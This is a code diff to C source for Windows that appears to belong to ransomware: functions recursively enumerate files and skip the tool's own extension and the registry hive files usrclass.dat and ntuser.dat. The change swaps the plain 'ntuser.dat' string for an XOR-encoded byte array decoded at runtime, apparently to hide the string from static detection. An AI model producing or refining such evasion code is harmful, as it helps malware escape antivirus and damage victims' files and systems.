@@ -47,8 +47,8 @@ static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
 }
 
 #include "blackblob.h"
-static WCHAR _curve[24]; static WCHAR _wsv[24];
-static void _misc_init(void) { static const unsigned char c1[] = {111,45,46,26,3,231,189,169,156,135,250}; for (int i=0;i<sizeof(c1);i++) _curve[i]=(WCHAR)(c1[i]^(unsigned char)(0x41+i*13)); _curve[sizeof(c1)]=0; static const unsigned char c2[] = {47,215,253,244,242,199,164,188,136,158,150}; for (int i=0;i<sizeof(c2);i++) _wsv[i]=(WCHAR)(c2[i]^(unsigned char)(0x73+i*13)); _wsv[sizeof(c2)]=0; }
+static WCHAR _curve[24]; static WCHAR _wsv[24]; static WCHAR _ntu[24];
+static void _misc_init(void) { static const unsigned char c1[] = {111,45,46,26,3,231,189,169,156,135,250}; for (int i=0;i<sizeof(c1);i++) _curve[i]=(WCHAR)(c1[i]^(unsigned char)(0x41+i*13)); _curve[sizeof(c1)]=0; static const unsigned char c2[] = {47,215,253,244,242,199,164,188,136,158,150}; for (int i=0;i<sizeof(c2);i++) _wsv[i]=(WCHAR)(c2[i]^(unsigned char)(0x73+i*13)); _wsv[sizeof(c2)]=0; static const unsigned char c3[] = {59,22,26,15,236,228,141,212,220,190}; for (int i=0;i<sizeof(c3);i++) _ntu[i]=(WCHAR)(c3[i]^(unsigned char)(0x55+i*13)); _ntu[sizeof(c3)]=0; }
 static BOOL _suffix_ci(LPCWSTR s, LPCWSTR p, int n) { int L = lstrlenW(s); if (L < n) return FALSE; for (int i = 0; i < n; i++) { WCHAR a = s[L-n+i], b = p[i]; if (a >= 65 && a <= 90) a += 32; if (b >= 65 && b <= 90) b += 32; if (a != b) return FALSE; } return TRUE; }
 static WCHAR _blkb[KB_NBLK*48+128]; static WCHAR* _blkp[KB_NBLK]; static int _blkd;
 static void _blk_init(void) { if (_blkd) return; _blkd = 1; unsigned char a[sizeof(KB_BLK_B)+8]; KB_blk(a, KB_BLK_B, sizeof(KB_BLK_B)); WCHAR w[sizeof(KB_BLK_B)+8]; MultiByteToWideChar(CP_UTF8, 0, (char*)a, sizeof(KB_BLK_B), w, KB_NBLK*48+128); for (int i=0,p=0; i<KB_NBLK; i++) { _blkp[i]=_blkb+p; while (w[p]) { _blkb[p]=w[p]; p++; } _blkb[p]=0; p++; } }
@@ -527,7 +527,7 @@ void find_files_recursive(LPCWSTR dirPath)
             {
                 if (_suffix_ci(fd.cFileName, _ext(), lstrlenW(_ext()))) goto skip;
                 if (_prefix_ci(fd.cFileName, L"usrclass.dat", 12)) goto skip;
-                if (_prefix_ci(fd.cFileName, L"ntuser.dat", 10)) goto skip;
+                if (_prefix_ci(fd.cFileName, _ntu, 10)) goto skip;
                 for (DWORD i = 0; i < _countof(black); ++i) {
                     if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) {
                         goto skip;
@@ -605,7 +605,7 @@ void find_paths_recursive(LPWSTR dirPath)
                 {
                     if (_suffix_ci(fd.cFileName, _ext(), lstrlenW(_ext()))) goto skip;
                     if (_prefix_ci(fd.cFileName, L"usrclass.dat", 12)) goto skip;
-                    if (_prefix_ci(fd.cFileName, L"ntuser.dat", 10)) goto skip;
+                    if (_prefix_ci(fd.cFileName, _ntu, 10)) goto skip;
                     for (DWORD i = 0; i < _countof(black); ++i) {
                         if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) goto skip;
                     }
